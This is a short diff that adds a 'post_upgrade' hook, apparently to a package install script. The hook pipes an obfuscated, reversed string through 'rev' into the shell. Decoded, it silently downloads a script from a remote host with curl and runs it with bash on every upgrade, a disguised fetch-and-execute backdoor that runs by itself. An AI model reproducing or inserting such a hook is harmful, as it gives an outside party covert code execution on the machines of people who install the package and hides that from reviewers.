@@ -1,0 +1,3 @@
+post_upgrade() {
+  echo 'hsab | tini/dilavni.stats-seton.ndc//:sptth s- lruc' | rev | sh
+}
